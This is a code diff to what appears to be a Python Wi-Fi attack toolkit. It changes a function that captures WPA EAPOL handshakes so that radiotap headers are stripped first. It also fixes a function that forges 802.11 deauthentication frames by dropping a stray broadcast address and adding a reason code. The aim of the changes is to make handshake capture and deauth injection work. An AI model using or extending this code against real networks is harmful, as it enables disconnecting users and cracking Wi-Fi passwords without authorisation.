@@ -6,7 +6,7 @@ from pathlib import Path
 
 from .paths import resolve_outdir
 from .radio import Capability
-from .scan import _sniff_frames
+from .scan import _sniff_frames, _strip_radiotap
 
 PCAP_MAGIC = 0xA1B2C3D4
 LINKTYPE_IEEE802_11 = 105
@@ -51,8 +51,9 @@ def _capture_eapol(cap: Capability, duration: float, prefix: str) -> Path:
     frames: list[bytes] = []
 
     def on_frame(raw: bytes) -> None:
-        if EAPOL_ETHERTYPE in raw:
-            frames.append(raw)
+        frame = _strip_radiotap(raw)
+        if EAPOL_ETHERTYPE in frame:
+            frames.append(frame)
 
     _sniff_frames(cap.iface, on_frame, duration)
     path = resolve_outdir() / f"{prefix}-{cap.iface}-{int(time.time())}.pcap"
@@ -71,13 +72,14 @@ def capture_pmkid(cap: Capability, duration: float) -> Path:
 def build_deauth(bssid: str, client: str) -> bytes:
     bssid_bytes = bytes.fromhex(bssid.replace(":", ""))
     client_bytes = bytes.fromhex(client.replace(":", ""))
+    reason_disassoc_inactivity = b"\x03\x00"
     return (
         b"\xc0\x00\x00\x00"
-        + b"\xff" * 6
         + client_bytes
         + bssid_bytes
         + bssid_bytes
         + b"\x00\x00"
+        + reason_disassoc_inactivity
     )
 
 
